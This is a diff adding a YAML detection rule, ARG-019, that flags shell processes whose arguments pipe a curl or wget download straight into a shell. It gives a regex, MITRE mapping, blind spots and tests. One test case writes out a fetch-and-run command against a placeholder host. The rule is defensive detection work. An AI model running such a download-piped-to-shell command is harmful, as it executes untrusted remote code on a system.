@@ -1,0 +1,18 @@
+id: ARG-019
+title: Download piped into a shell
+severity: medium
+tactic: Command and Control
+technique: T1105
+event: exec
+description: >
+  A one-liner that fetches code and runs it without ever saving it.
+blind_spots: >
+  The same pipeline typed into an interactive shell never appears in one argv.
+when:
+  exe_name: {in: [sh, bash, dash, zsh, ksh, ksh93, mksh, fish, ash, busybox]}
+  args: {matches: '\b(curl|wget)\b[^|;]*\|\s*(sudo\s+)?(/\S*/)?(ba|da|z|k)?sh\b'}
+tests:
+  match:
+    - {exe_name: sh, args: 'sh -c curl -s http://x/a | sh'}
+  ignore:
+    - {exe_name: sh, args: 'sh -c curl -s http://x/a | jq .'}
